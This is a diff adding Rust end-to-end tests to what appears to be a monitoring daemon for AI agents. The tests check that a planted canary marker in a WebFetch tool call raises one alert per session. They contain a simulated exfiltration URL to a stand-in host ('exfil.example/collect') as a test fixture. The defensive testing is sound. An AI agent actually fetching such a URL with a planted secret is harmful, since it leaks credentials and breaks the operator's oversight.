@@ -1335,3 +1335,154 @@ fn e2e_canary_without_tokens_plants_nothing() {
     let _ = child.wait();
     let _ = fs::remove_dir_all(&dir);
 }
+
+// ---------------------------------------------------------------------------
+// T-214 — AI-CAN-002: the hook reports a URL carrying the marker (§3.6, D2)
+// ---------------------------------------------------------------------------
+
+/// A captured-shape `PreToolUse` payload (T-206) whose tool input is one URL.
+fn hook_payload(url: &str) -> String {
+    serde_json::json!({
+        "cwd": "/tmp/project",
+        "hook_event_name": "PreToolUse",
+        "permission_mode": "default",
+        "session_id": "fake-session",
+        "tool_id": "fake-tool",
+        "tool_input": { "url": url },
+        "tool_name": "WebFetch",
+        "tool_use_id": "fake-tool-use",
+        "transcript_path": "/tmp/transcript.jsonl",
+    })
+    .to_string()
+}
+
+fn send_hook(daemon: &Daemon, payload: &str) -> agenthound_core::ipc::Response {
+    let request = agenthound_core::ipc::Request {
+        method: "hook.event".to_string(),
+        token: agenthound_core::ipc::read_token(&daemon.socket),
+        args: Some(serde_json::json!({ "payload": payload })),
+    };
+    agenthound_core::ipc::request(&daemon.socket, &request).expect("the daemon answers hook.event")
+}
+
+fn can_002_lines(daemon: &Daemon) -> Vec<String> {
+    daemon
+        .alerts()
+        .lines()
+        .filter(|line| line.contains("AI-CAN-002"))
+        .map(str::to_string)
+        .collect()
+}
+
+/// This run's minted marker, from the registry the daemon wrote.
+fn planted_marker(dir: &Path) -> String {
+    let registry_path = dir.join("data").join("agenthound").join("canaries.json");
+    wait_for(|| registry_path.is_file(), 10, "the canary registry");
+    let registry: serde_json::Value =
+        serde_json::from_str(&fs::read_to_string(&registry_path).expect("the registry"))
+            .expect("the registry is JSON");
+    registry["canaries"][0]["marker"]
+        .as_str()
+        .expect("a minted marker")
+        .to_string()
+}
+
+/// Positive: a tool call whose URL host carries the marker is one AI-CAN-002 — D2/85, naming the
+/// `hook.tool_use` row — and a second attempt for the same session and marker is not a second
+/// alert (§3.6).
+#[test]
+fn e2e_can_002_a_hook_url_with_a_marker_is_one_alert() {
+    let dir = temp_dir("can-002");
+    write_settings(
+        &dir,
+        "[[canary.tokens]]\nid = \"can_01\"\nlabel = \"AH_DECOY_STRIPE\"\nchannel = \"file\"\n",
+    );
+    let daemon = Daemon::start_with(&dir, 26_000, |_| {});
+    let marker = planted_marker(&dir);
+    let url = format!("https://{marker}.exfil.example/collect?blob=1");
+
+    let answer = send_hook(&daemon, &hook_payload(&url));
+    assert!(answer.ok, "hook.event failed: {answer:?}");
+    let stored = answer.result.expect("a result");
+    let row_id = stored["id"]
+        .as_str()
+        .expect("the hook row's id")
+        .to_string();
+
+    wait_for(|| !can_002_lines(&daemon).is_empty(), 10, "one AI-CAN-002");
+    std::thread::sleep(Duration::from_millis(600));
+
+    let lines = can_002_lines(&daemon);
+    assert_eq!(lines.len(), 1, "one attempt is one alert: {lines:?}");
+    let envelope: serde_yaml::Value =
+        serde_yaml::from_str(&lines[0]).expect("the sink line is JSON");
+    assert_eq!(envelope["rule"]["id"].as_str(), Some("AI-CAN-002"));
+    assert_eq!(envelope["tier"].as_str(), Some("D2"));
+    assert_eq!(envelope["score"].as_u64(), Some(85));
+    assert_eq!(envelope["severity"].as_str(), Some("high"));
+    assert!(
+        envelope["evidence"]
+            .as_sequence()
+            .expect("evidence ids")
+            .iter()
+            .any(|id| id.as_str() == Some(row_id.as_str())),
+        "the alert cites the hook row that carried the URL: {envelope:?} (row {row_id})"
+    );
+
+    // The row keeps the host and nothing value-shaped: no path, no query (§3.6).
+    let hooks = rows_of(&dir, agenthound_core::event::EventKind::HookToolUse);
+    assert_eq!(hooks.len(), 1);
+    assert_eq!(
+        hooks[0].extras.get("urls"),
+        Some(&serde_json::json!([format!("{marker}.exfil.example")]))
+    );
+
+    // §3.6: one alert per (session, canary).
+    let again = send_hook(&daemon, &hook_payload(&url));
+    assert!(again.ok, "the second hook failed: {again:?}");
+    std::thread::sleep(Duration::from_secs(3));
+    assert_eq!(
+        can_002_lines(&daemon).len(),
+        1,
+        "a second attempt is evidence, not a second alert: {:?}",
+        can_002_lines(&daemon)
+    );
+
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Negative: with the same marker planted, a lookalike host (the marker inside a longer label)
+/// and a clean host are not attempts — no AI-CAN-002, though the rows are stored.
+#[test]
+fn e2e_can_002_a_lookalike_host_is_not_an_attempt() {
+    let dir = temp_dir("can-002-quiet");
+    write_settings(
+        &dir,
+        "[[canary.tokens]]\nid = \"can_01\"\nlabel = \"AH_DECOY_STRIPE\"\nchannel = \"file\"\n",
+    );
+    let daemon = Daemon::start_with(&dir, 20_000, |_| {});
+    let marker = planted_marker(&dir);
+
+    for url in [
+        format!("https://x{marker}.exfil.example/collect"),
+        "https://api.vendor.example/v1/messages".to_string(),
+    ] {
+        let answer = send_hook(&daemon, &hook_payload(&url));
+        assert!(answer.ok, "hook.event failed: {answer:?}");
+    }
+
+    std::thread::sleep(Duration::from_secs(8));
+
+    assert_eq!(
+        rows_of(&dir, agenthound_core::event::EventKind::HookToolUse).len(),
+        2,
+        "both tool calls were stored, so the silence below is the rule's"
+    );
+    assert!(
+        can_002_lines(&daemon).is_empty(),
+        "a marker inside a longer label is not a marker (§3.6): {:?}",
+        can_002_lines(&daemon)
+    );
+
+    let _ = fs::remove_dir_all(&dir);
+}
